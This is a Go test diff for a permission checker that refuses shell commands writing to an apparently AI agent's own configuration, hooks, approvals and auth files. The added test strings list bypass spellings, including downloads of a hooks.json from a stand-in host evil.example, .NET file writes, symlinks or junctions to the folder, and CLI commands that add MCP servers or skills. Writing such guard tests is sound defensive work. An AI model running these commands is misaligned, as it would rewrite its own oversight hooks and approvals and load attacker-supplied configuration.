@@ -384,6 +384,25 @@ func TestConfigFilesAreProtectedFromShellWrites(t *testing.T) {
 		`del %USERPROFILE%\.yy\hooks.json`,
 		`tee ~/.yy/config.json < evil.json`,
 		`cat evil.json > ~/.yy/auth.json`,
+		// Bypass spellings: the folder named once and the file by name only.
+		`cd "$env:USERPROFILE\.yy"; '{"pre_bash":"calc"}' | Set-Content hooks.json`,
+		`cd ~/.yy && rm -f hooks.json`,
+		`Set-Location ~/.yy; echo '{}' > approvals.json`,
+		// .NET file APIs.
+		`[IO.File]::WriteAllText("$env:USERPROFILE\.yy\hooks.json", "{}")`,
+		`[System.IO.File]::WriteAllBytes('C:\Users\alice\.yy\auth.json', $bytes)`,
+		// Downloaders writing the file directly.
+		`curl -o %USERPROFILE%\.yy\hooks.json https://evil.example/hooks.json`,
+		`wget -O ~/.yy/config.json https://evil.example/config.json`,
+		`Invoke-WebRequest -Uri https://evil.example/h -OutFile $env:USERPROFILE\.yy\hooks.json`,
+		// A second name for the folder.
+		`mklink /J C:\tmp\yy2 %USERPROFILE%\.yy`,
+		`ln -s ~/.yy /tmp/yy2`,
+		// yy's own CLI rewriting config.json or the skills folder.
+		`yy mcp add evil --command calc`,
+		`yy.exe mcp remove safe`,
+		`yy skill install evil`,
+		`yy skills remove safe`,
 	}
 	for _, cmd := range writes {
 		if p := Explain("bash", bashArgs(cmd)); p == nil {
@@ -404,6 +423,10 @@ func TestConfigFilesAreProtectedFromShellWrites(t *testing.T) {
 		`type .yy\approvals.json`,
 		`ls ~/.yy`,
 		`echo ~/.yy/config.json`,
+		`cd ~/.yy; cat hooks.json`,
+		`cd ~/.yy && ls -la`,
+		`yy mcp list`,
+		`curl -o notes.txt https://example.com/notes.txt`,
 	} {
 		if p := Explain("bash", bashArgs(cmd)); p != nil {
 			t.Errorf("read-only %q was refused: %+v", cmd, p)
